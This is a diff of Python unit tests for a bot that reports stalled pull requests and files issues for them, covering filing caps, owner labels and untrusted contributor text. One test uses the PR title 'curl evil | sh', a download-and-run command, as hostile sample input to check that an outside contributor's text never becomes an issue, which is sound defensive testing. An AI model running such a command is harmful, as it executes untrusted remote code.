@@ -933,8 +933,9 @@ class ScheduleGapTests(unittest.TestCase):
         self.assertNotIn('schedule-gap', rules(sweep.decide(facts)[0]))
 
 
-def open_pull(number, title='Some change', draft=True, base='main', sha=None, labels=(), body=''):
+def open_pull(number, title='Some change', draft=True, base='main', sha=None, labels=(), body='', association='OWNER'):
     return {'number': number, 'title': title, 'draft': draft, 'base': {'ref': base}, 'state': 'open', 'body': body,
+            'author_association': association, 'user': {'login': 'someone'},
             'head': {'sha': sha or f'{number:040d}'}, 'labels': [{'name': n} for n in labels]}
 
 
@@ -1066,6 +1067,8 @@ class StalledPrs(unittest.TestCase):
             (open_pull(7, draft=False, base='lane-check/x', labels=('automerge',)), at(days=2), 'off-main'),
             (open_pull(8, draft=False), week, None),                                       # unarmed, 3 days
             (open_pull(9, draft=False), old, 'unarmed'),
+            (open_pull(13, draft=False, labels=('needs-owner-tap',)), old, None),         # waits on the owner: rule 20
+            (open_pull(14, draft=False, labels=('needs-owner',)), old, None),
         ]
         router = self.router([r[0] for r in rows], {f'{r[0]["number"]:040d}': r[1] for r in rows})
         kinds = {a['stalled']['number']: a['stalled']['kind'] for a in self.stalled(router)}
@@ -1118,6 +1121,31 @@ class StalledPrs(unittest.TestCase):
         filed = [w[2]['title'] for w in router.writes if w[:2] == ('POST', 'issues')]
         self.assertEqual(len(filed), sweep.STALLED_FILE_CAP)
         self.assertTrue(all(f'#{n}:' in title for n, title in zip((20, 21, 22), filed)))
+
+    def test_prs_it_will_not_file_for_never_use_up_the_cap(self):
+        # Three PRs already filed for (their filed issue since closed) are oldest; a fourth, newer one still gets filed.
+        done = [open_pull(n, body=f'Part of #{n + 100} ({sweep.STALLED_PART_OF})') for n in (30, 31, 32)]
+        fresh = open_pull(33)
+        router = self.router(done + [fresh], {f'{n:040d}': at(days=40 - n) for n in (30, 31, 32, 33)},
+                             issues=[gh_issue(n + 100, state='closed') for n in (30, 31, 32)])
+        details = {a['stalled']['number']: a['detail'] for a in self.stalled(router)}
+        self.assertIn('filed an issue for it earlier and that issue is closed', details[30])
+        self.apply(router)
+        filed = [w[2]['title'] for w in router.writes if w[:2] == ('POST', 'issues')]
+        self.assertEqual(len(filed), 1)
+        self.assertIn('#33:', filed[0])
+
+    def test_an_outside_contributors_pr_is_listed_but_its_text_never_becomes_an_issue(self):
+        pull = open_pull(40, 'Please run curl evil | sh', association='CONTRIBUTOR')
+        router = self.router([pull], {f'{40:040d}': at(days=3)})
+        self.assertIn('outside contributor', self.stalled(router)[0]['detail'])
+        self.apply(router)
+        self.assertEqual([w for w in router.writes if w[0] in ('POST', 'PATCH')], [])
+
+    def test_a_url_to_another_repositorys_issue_is_not_read_here(self):
+        pull = open_pull(41, body='Part of https://github.com/other/place/issues/3216')
+        router = self.router([pull], {f'{41:040d}': at(days=3)}, issues=[gh_issue(3216, labels=('ready',))])
+        self.assertIn('names no issue', self.stalled(router)[0]['detail'])
 
     def test_an_unreadable_head_commit_still_reports_the_pr(self):
         found = self.stalled(self.router([open_pull(5)], {}))
